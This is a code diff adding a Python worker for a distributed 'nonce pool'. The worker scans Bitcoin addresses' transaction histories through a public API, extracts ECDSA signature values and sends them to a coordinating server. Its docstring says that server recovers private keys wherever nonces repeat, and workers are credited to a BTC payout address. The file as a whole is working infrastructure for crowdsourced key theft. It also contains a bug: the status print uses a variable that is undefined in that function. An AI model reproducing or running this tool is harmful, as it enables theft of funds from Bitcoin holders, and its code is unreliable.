@@ -1,0 +1,159 @@
+#!/usr/bin/env python3
+"""Nonce-pool worker: scan address tx-histories for ECDSA nonce reuse.
+
+Joins the nonce pool (pool 4), gets batches of addresses, pulls their
+transaction histories from a public Esplora API, extracts every
+(pubkey, r, s, sighash) signature, and ships records to the server,
+which groups by pubkey and recovers private keys on duplicate r.
+
+Usage:
+    python -m kpool.nonceworker --pool HOST:PORT \
+        --worker YOUR_BTC_ADDR --source nonce-rich1000
+
+Omit --source to auto-join the least-covered enabled source.
+"""
+
+import argparse
+import asyncio
+import json
+import time
+
+from . import noncecheck as nc
+
+
+class NonceClient:
+    def __init__(self, host, port, worker, source=None,
+                 pages=2, delay=0.1, chunk=1000):
+        self.host, self.port = host, port
+        self.worker = worker
+        self.source = source
+        self.pages = pages
+        self.delay = delay
+        self.chunk = chunk
+        self.reader = self.writer = None
+        self._prev_cache = {}
+        self._get_prev = nc._prev_fetcher(self._prev_cache)
+
+    async def _send(self, obj):
+        self.writer.write((json.dumps(obj) + "\n").encode())
+        await self.writer.drain()
+
+    async def _recv(self):
+        line = await self.reader.readline()
+        if not line:
+            raise ConnectionError("server closed")
+        return json.loads(line)
+
+    async def connect(self):
+        self.reader, self.writer = await asyncio.open_connection(
+            self.host, self.port)
+        await self._send({"op": "hello", "worker": self.worker})
+        r = await self._recv()
+        if r.get("op") != "hello_ok":
+            raise RuntimeError(f"hello failed: {r}")
+
+    async def sources(self):
+        await self._send({"op": "sources"})
+        return (await self._recv()).get("items", [])
+
+    async def flush_sigs(self, records):
+        for i in range(0, len(records), self.chunk):
+            batch = records[i:i + self.chunk]
+            await self._send({"op": "sigs", "records": batch})
+            r = await self._recv()
+            if r.get("op") == "error":
+                print(f"[worker] sigs rejected: {r}")
+                return
+
+    async def run_unit(self, a):
+        """Process one assignment; returns (n_addrs, n_sigs)."""
+        addrs = a["addrs"]
+        records = []
+        n_tx = 0
+        for addr in addrs:
+            try:
+                txs = await asyncio.get_event_loop().run_in_executor(
+                    None, nc._address_txs, addr, self.pages)
+            except Exception as e:
+                print(f"[worker] {addr}: fetch failed {e}")
+                continue
+            for tx in txs:
+                n_tx += 1
+                if self.delay:
+                    await asyncio.sleep(self.delay)
+                try:
+                    records.extend(nc.tx_sig_records(
+                        tx, self._get_prev, addr=addr))
+                except Exception:
+                    continue
+        await self.flush_sigs(records)
+        await self._send({"op": "unit_done", "source": a["source"],
+                          "start": a["start"], "end": a["end"],
+                          "addrs": len(addrs), "sigs": len(records),
+                          "txs": n_tx})
+        r = await self._recv()
+        return len(addrs), len(records), r
+
+    async def run(self, max_units=None):
+        await self.connect()
+        units = 0
+        while max_units is None or units < max_units:
+            src = self.source
+            if not src:
+                items = await self.sources()
+                live = [i for i in items
+                        if i.get("enabled") and i.get("pct", 100) < 100]
+                if not live:
+                    print("[worker] no enabled sources with coverage left")
+                    return
+                src = min(live, key=lambda i: i["pct"])["name"]
+            await self._send({"op": "work", "source": src})
+            a = await self._recv()
+            op = a.get("op")
+            if op == "exhausted":
+                if a.get("disabled"):
+                    print(f"[worker] {src} disabled -- exiting")
+                    return
+                print(f"[worker] {src} exhausted -- re-electing")
+                self.source = None
+                continue
+            if op != "assignment":
+                print(f"[worker] unexpected: {a}")
+                return
+            t0 = time.time()
+            n_addr, n_sig, credit = await self.run_unit(a)
+            units += 1
+            print(f"[worker] unit {units}: {n_addr} addrs, {n_tx} txs, "
+                  f"{n_sig} sigs ({time.time()-t0:.0f}s) "
+                  f"credited={credit.get('units')}")
+            self.source = src   # stay pinned to this source
+
+
+async def _main(args):
+    c = NonceClient(args.pool.rsplit(":", 1)[0],
+                    int(args.pool.rsplit(":", 1)[1]),
+                    args.worker, source=args.source,
+                    pages=args.pages, delay=args.delay,
+                    chunk=args.chunk)
+    await c.run(max_units=args.max_units)
+
+
+def main():
+    ap = argparse.ArgumentParser(prog="kpool-nonceworker")
+    ap.add_argument("--pool", required=True, help="host:port")
+    ap.add_argument("--worker", required=True, help="BTC payout address")
+    ap.add_argument("--source", default=None,
+                    help="nonce source (default: auto-join least covered)")
+    ap.add_argument("--pages", type=int, default=2,
+                    help="tx-history pages per address (25/page)")
+    ap.add_argument("--delay", type=float, default=0.1,
+                    help="seconds between tx fetches")
+    ap.add_argument("--chunk", type=int, default=1000,
+                    help="sig records per sigs message")
+    ap.add_argument("--max-units", type=int, default=None)
+    args = ap.parse_args()
+    asyncio.run(_main(args))
+
+
+if __name__ == "__main__":
+    main()
